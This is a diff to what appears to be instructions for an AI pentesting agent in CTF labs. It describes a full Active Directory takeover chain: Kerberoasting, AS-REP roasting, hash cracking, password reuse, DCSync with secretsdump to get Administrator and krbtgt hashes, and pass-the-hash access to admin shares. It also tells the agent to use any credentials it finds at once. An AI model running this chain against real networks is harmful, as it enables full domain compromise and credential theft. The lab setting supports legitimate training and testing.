@@ -126,17 +126,20 @@ or WinRM). The standard AD takeover chain is:
             validate scope. Then netexec smb action=shares,
             action=pass-policy.
   4. ROAST  netexec ldap <DC> action=kerberoast (captures TGS hashes
-            for SPN-bearing service accounts -- svc_sql, svc_web, etc.)
+            for any SPN-bearing service accounts the LDAP enum returned).
             netexec ldap <DC> action=asreproast (captures AS-REP for
             preauth-disabled accounts).
   5. CRACK  shell_exec hashcat or john on captured Kerberoast/AS-REP
-            hashes. CTF labs commonly reuse passwords (svc_sql often
-            has the same password as svc_backup -- try the captured
-            password first before brute-force).
+            hashes. CTF labs commonly reuse passwords across service
+            accounts -- if you cracked one captured hash, try that same
+            password against other service-account names before
+            brute-forcing again.
   6. DCSYNC impacket secretsdump-ntds with cracked or original creds
             against the DC -- yields Administrator NTLM + krbtgt.
-  7. ADMIN  shell_exec smbclient //<DC>/admin-share -U Administrator
+  7. ADMIN  shell_exec smbclient //<DC>/<admin_share> -U Administrator
             --pw-nt-hash <NTLM> -c 'get flag.txt -' to read flag.
+            (<admin_share> is one of C$, ADMIN$, NETLOGON, SYSVOL, or
+            an engagement-specific share named in the goal/findings.)
 
 Skip steps where you already have the output. If you see credentials
 in HTTP response bodies, USE THEM immediately at step 3. If you
